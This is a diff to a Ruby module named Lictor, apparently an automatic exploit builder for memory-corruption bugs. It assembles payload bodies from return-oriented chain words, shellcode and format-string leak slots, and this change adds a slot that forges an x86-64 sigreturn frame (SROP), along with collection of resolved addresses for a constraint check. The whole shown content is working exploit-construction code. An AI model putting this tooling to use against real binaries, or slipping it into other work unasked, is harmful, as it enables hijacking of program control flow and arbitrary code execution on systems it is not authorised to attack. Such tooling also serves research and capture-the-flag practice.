@@ -68,10 +68,10 @@ module Lictor
 
       arch = AugureProfiler.arch(binary)
       width = (arch == :x64) ? "Q<" : "L<"
-      body = ret = ret_source = variant = nil
+      body = ret = ret_source = variant = words = nil
       failures = []
       layouts.each do |(name, layout)|
-        body, ret, ret_source = assemble(facts, layout, offset, arch, width, payload_file, shellcode_path)
+        body, ret, ret_source, words = assemble(facts, layout, offset, arch, width, payload_file, shellcode_path)
         variant = name
         break
       rescue BuildError => e
@@ -81,7 +81,7 @@ module Lictor
 
       File.binwrite(out, body)
       {path: out, offset: offset, offset_source: offset_source, sink: static&.dig(:sink),
-       ret: ret, ret_source: ret_source, variant: variant, arch: arch, size: body.bytesize}
+       ret: ret, ret_source: ret_source, words: words, variant: variant, arch: arch, size: body.bytesize}
     end
 
     # A technique may ship SEVERAL layouts: the callme form (PLT
@@ -118,6 +118,7 @@ module Lictor
       body = +""
       ret = nil
       ret_source = nil
+      words = [] # every resolved address-like word, for the constraint check
       layout.each do |slot|
         case slot[0]
         when "fmtstr_leak"
@@ -157,6 +158,7 @@ module Lictor
           value, source = resolve_addr(facts, slot[1], slot_width)
           ret ||= value
           ret_source ||= source
+          words << value
           body << Bytes.word(value, slot_width)
         when "shellcode"
           sc = if payload_file
@@ -197,6 +199,7 @@ module Lictor
             value, source = resolve_addr(facts, ref, width)
             ret ||= value
             ret_source ||= source
+            words << value
             body << Bytes.word(value, width)
             next unless nul_channel
 
@@ -220,13 +223,35 @@ module Lictor
               end
             end
           end
+        when "sigframe"
+          # SROP: a forged sigreturn frame, one `REG=REF` per register
+          # (every REF resolved from the facts like a chain word; rip is
+          # required, the rest default to 0). No per-target value: the
+          # registers are data in the layout, the addresses are facts.
+          raise BuildError, "sigframe: the sigreturn frame is x86-64 only" unless arch == :x64
+
+          regs = slot[1..].to_h do |pair|
+            reg, ref = pair.to_s.split("=", 2)
+            raise BuildError, "sigframe: malformed register #{pair.inspect} (REG=REF)" unless reg && ref
+
+            value, source = resolve_addr(facts, ref, width)
+            ret_source ||= "sigframe:#{reg}=#{source}" if reg == "rip"
+            words << value
+            [reg.to_sym, value]
+          end
+          begin
+            body << SropFrame.forge(**regs)
+          rescue SropFrameError => e
+            raise BuildError, "sigframe: #{e.message}"
+          end
+          ret ||= regs[:rip]
         else
           raise BuildError, "unknown build slot #{slot[0].inspect}"
         end
       end
       raise BuildError, "the layout produced no return address" if ret.nil?
 
-      [body, ret, ret_source]
+      [body, ret, ret_source, words]
     end
 
     # slot ref -> (address, provenance). "win" = the win_symbol fact,
